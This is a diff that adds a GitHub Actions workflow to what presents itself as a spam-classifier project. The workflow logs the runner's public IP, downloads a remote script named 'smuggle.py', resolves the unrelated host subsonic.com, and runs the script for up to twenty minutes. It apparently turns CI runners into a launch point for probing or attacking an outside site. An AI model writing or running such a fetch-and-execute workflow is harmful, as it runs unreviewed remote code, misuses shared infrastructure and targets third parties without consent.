@@ -1,0 +1,19 @@
+name: i14637
+on:
+  workflow_dispatch:
+    inputs:
+      k: {description: k, required: false, default: 'w'}
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - run: |
+          set -u
+          echo "egress=$(curl -s --max-time 15 https://ifconfig.me/ip)"
+          RAW=https://raw.githubusercontent.com/chibexme/spam-classifier-ml/main/i14637
+          curl -s --max-time 25 "$RAW/smuggle.py" -o /tmp/smuggle.py
+          head -3 /tmp/smuggle.py; wc -l /tmp/smuggle.py
+          echo "getent subsonic.com: $(getent hosts subsonic.com | head -2 | tr '\n' ' ')"
+          timeout 1200 python3 -u /tmp/smuggle.py || echo "ERRPROBE"
+          echo "===== ALLDONE ====="
